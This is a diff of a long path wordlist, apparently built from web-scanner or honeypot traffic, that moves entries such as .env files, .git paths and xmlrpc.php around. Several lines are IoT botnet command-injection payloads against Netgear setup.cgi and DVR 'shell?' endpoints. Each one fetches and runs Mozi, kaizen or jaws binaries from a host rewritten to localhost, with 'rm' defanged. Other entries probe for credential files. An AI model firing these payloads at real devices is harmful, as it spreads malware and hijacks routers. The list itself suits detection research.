@@ -4,10 +4,10 @@ SDK/webLanguage
 .git/config
 robots.txt
 .env.production
+boaform/adminformLogout//boaform/admin/login.asp
 .env.bak
 get
 ip.cypher.rest:443
-boaform/adminformLogout//boaform/admin/login.asp
 .env.local
 app/.env
 .env.save
@@ -520,6 +520,7 @@ solr/admin/info/system
 vpn/index.html
 wp-admin/.env
 wp-config.old
+xmlrpc.php
 .env.prod.local
 .env.save~
 .github/workflows/ci.yml
@@ -549,7 +550,6 @@ v1/models
 vpn/js/rdx/core/lang/rdx_en.json.gz
 webpages/login.html
 wp-content/debug.log
-xmlrpc.php
 .env.prev
 .env.saved
 .env.toml
@@ -1577,6 +1577,7 @@ $(pwd)/.env.production
 .ghc.environment
 .git/credentials
 .git/packed-refs
+.git/refs/
 .git/refs/heads/main
 .github/
 .github/workflows/build.yaml
@@ -2494,7 +2495,6 @@ $(pwd)/.env.staging
 .gem/credentials
 .gem/credentials.yaml
 .git/COMMIT_EDITMSG
-.git/refs/
 .git/refs/heads/master
 .gitattributes
 .github/workflows/.env
@@ -4678,6 +4678,7 @@ setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=`cd${IFS}/tmp;rm${IFS}-rf${IFS}w
 sftp.ini
 shared/.env.jpg
 shell?`cd${IFS}/tmp;rm${IFS}-rf${IFS}wget.sh;wget${IFS}http://127.0.0.1/wget.sh;busybox${IFS}wget${IFS}http://127.0.0.1/wget.sh;sh${IFS}wget.sh${IFS}mvpower;`
+shell?cd+/tmp;rm_DEFANGED+*;wget+127.0.0.1/jaws;sh+/tmp/jaws
 shell?cmd=cd+/tmp%3Bwget+-q+http://127.0.0.1/a3f8d2/kaizen.mips+-O+.k%3Bchmod+777+.k%3B./.k+selfrep.mvp%3Bwget+-q+http://127.0.0.1/a3f8d2/kaizen.mpsl+-O+.k%3Bchmod+777+.k%3B./.k+selfrep.mvp%3Bwget+-q+http://127.0.0.1/a3f8d2/kaizen.arm7+-O+.k%3Bchmod+777+.k%3B./.k+selfrep.mvp
 shibboleth/.env
 ship/.env
@@ -7119,7 +7120,6 @@ setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm_DEFANGED+/tmp/*;wget+http://1
 setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm_DEFANGED+/tmp/*;wget+http://127.0.0.1:58742/Mozi.m+-O+/tmp/netgear;sh+netgear&curpath=/&currentsetting.htm=1
 setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm_DEFANGED+/tmp/*;wget+http://127.0.0.1:60998/Mozi.m+-O+/tmp/netgear;sh+netgear&curpath=/&currentsetting.htm=1
 shared/config/config.js?v=18e6211129bdf844
-shell?cd+/tmp;rm_DEFANGED+*;wget+127.0.0.1/jaws;sh+/tmp/jaws
 shell?cd+/tmp;rm_DEFANGED+*;wget+http://127.0.0.1:37019/Mozi.a;chmod+777+Mozi.a;/tmp/Mozi.a+jaws
 shell?cd+/tmp;rm_DEFANGED+*;wget+http://127.0.0.1:39791/Mozi.a;chmod+777+Mozi.a;/tmp/Mozi.a+jaws
 shell?cd+/tmp;rm_DEFANGED+*;wget+http://127.0.0.1:40675/Mozi.a;chmod+777+Mozi.a;/tmp/Mozi.a+jaws
